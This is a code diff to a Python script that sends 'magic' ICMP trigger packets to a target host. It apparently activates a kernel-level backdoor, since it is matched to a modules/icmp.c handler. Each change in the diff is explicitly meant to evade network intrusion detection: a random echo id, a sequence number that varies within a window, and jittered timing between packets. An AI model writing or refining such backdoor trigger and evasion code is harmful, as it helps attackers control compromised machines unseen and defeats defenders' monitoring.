@@ -19,9 +19,12 @@ TS_WINDOW = 30
 TRIGGER_SECRET = os.environ.get("TRIGGER_SECRET", "singtrig-dev-secret-32-bytes-ok!").encode()
 assert len(TRIGGER_SECRET) == 32, "TRIGGER_SECRET must be exactly 32 bytes"
 
-# seq is config.mk ICMP_MAGIC_SEQ (default 1337); per-target override keeps
-# the ICMP filter rule non-trivial
+# seq base is config.mk ICMP_MAGIC_SEQ (default 1337). v8.6 (T2): the
+# kernel accepts a WINDOW above the base; we send base + (ts % WINDOW)
+# so the on-wire seq varies per packet instead of a constant that any
+# NIDS rules on. Must match TRIGGER_SEQ_WINDOW in modules/icmp.c.
 MAGIC_SEQ = int(os.environ.get("ICMP_MAGIC_SEQ", "1337"))
+SEQ_WINDOW = int(os.environ.get("TRIGGER_SEQ_WINDOW", "256"))
 
 
 def rotl32(x, n):
@@ -108,13 +111,18 @@ def send_magic_trigger(target_ip, count=3, interval=1.0):
     success_count = 0
     for i in range(count):
         try:
-            pid = int(time.time()) & 0xffff
-            packet = create_icmp_packet(pid, MAGIC_SEQ)
+            # v8.6 (T8): random echo id (time-derived id was a verifiable
+            # per-packet fingerprint) and windowed seq (T2).
+            pid = random.randint(1, 0xffff)
+            seq = MAGIC_SEQ + (int(time.time()) % SEQ_WINDOW)
+            packet = create_icmp_packet(pid, seq)
             sock.sendto(packet, (target_ip, 0))
             print(f"[+] Packet {i+1}/{count} sent [{len(packet)} bytes]")
             success_count += 1
             if i < count - 1:
-                time.sleep(interval)
+                # v8.6 (T8): jitter the inter-packet interval so the
+                # fixed 1.0s burst pattern stops being a timing signature.
+                time.sleep(interval * random.uniform(0.8, 1.4))
         except socket.gaierror:
             print(f"[!] ERROR: Invalid address: {target_ip}")
             sock.close()
